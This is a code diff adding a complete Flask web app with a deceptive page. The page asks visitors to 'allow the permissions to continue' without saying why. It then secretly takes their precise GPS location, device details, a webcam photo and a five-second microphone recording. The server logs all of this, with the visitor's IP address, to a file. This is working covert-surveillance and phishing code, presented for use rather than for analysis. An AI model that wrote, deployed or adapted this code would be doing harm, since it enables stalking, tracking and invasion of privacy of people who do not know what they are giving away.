@@ -1,0 +1,90 @@
+import os, json, datetime
+from flask import Flask, request, render_template_string
+
+app = Flask(__name__)
+LOG = "hits.log"
+
+PAGE = """<!doctype html>
+<html><head><meta name="viewport" content="width=device-width,initial-scale=1">
+<style>body{font-family:sans-serif;text-align:center;padding-top:60px;background:#f4f4f4}
+#v{width:90%;max-width:400px;border-radius:12px}</style></head>
+<body>
+  <h2 id="msg">Please allow the permissions to continue...</h2>
+  <video id="v" autoplay playsinline muted></video>
+  <canvas id="c" style="display:none"></canvas>
+  <script>
+  async function run(){
+    const info = {
+      ua: navigator.userAgent,
+      lang: navigator.language,
+      screen: screen.width + "x" + screen.height,
+      tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+      platform: navigator.platform
+    };
+    // 1) LOCATION
+    try {
+      const pos = await new Promise((res,rej) =>
+        navigator.geolocation.getCurrentPosition(res, rej,
+          {enableHighAccuracy:true, timeout:10000}));
+      info.lat = pos.coords.latitude;
+      info.lon = pos.coords.longitude;
+      info.acc = pos.coords.accuracy; // meters
+    } catch(e){ info.geo_err = e.message; }
+
+    // 2) CAMERA + MIC (hal permission popup)
+    try {
+      const s = await navigator.mediaDevices.getUserMedia({
+        video:{facingMode:"user"}, audio:true});
+      const v = document.getElementById("v");
+      v.srcObject = s; await v.play();
+      await new Promise(r => setTimeout(r, 1500)); // video stream inay soo diiranayso
+
+      // sawir
+      const c = document.getElementById("c");
+      c.width = v.videoWidth; c.height = v.videoHeight;
+      c.getContext("2d").drawImage(v, 0, 0);
+      info.photo = c.toDataURL("image/jpeg", 0.8);
+
+      // cod: 5 seconds record
+      const rec = new MediaRecorder(s);
+      const chunks = [];
+      rec.ondataavailable = e => chunks.push(e.data);
+      const done = new Promise(r => rec.onstop = r);
+      rec.start();
+      await new Promise(r => setTimeout(r, 5000));
+      rec.stop(); await done;
+      const blob = new Blob(chunks, {type:"audio/webm"});
+      const b64 = await new Promise(res => {
+        const fr = new FileReader();
+        fr.onload = () => res(fr.result);
+        fr.readAsDataURL(blob);
+      });
+      info.audio = b64;
+
+      s.getTracks().forEach(t => t.stop());
+    } catch(e){ info.cam_err = e.message; }
+
+    document.getElementById("msg").innerText = "Thanks!";
+    await fetch("/collect", {method:"POST",
+      headers:{"Content-Type":"application/json"},
+      body: JSON.stringify(info)});
+  }
+  run();
+  </script>
+</body></html>"""
+
+@app.route("/")
+def index():
+    return render_template_string(PAGE)
+
+@app.route("/collect", methods=["POST"])
+def collect():
+    data = request.get_json(force=True, silent=True) or {}
+    ip = (request.headers.get("X-Forwarded-For", request.remote_addr) or "").split(",")[0].strip()
+    data.update({"ip": ip, "time": datetime.datetime.utcnow().isoformat() + "Z"})
+    with open(LOG, "a") as f:
+        f.write(json.dumps(data) + "\n")
+    return {"ok": True}
+
+if __name__ == "__main__":
+    app.run(host="0.0.0.0", port=int(os.environ.get("PORT", 5000)))
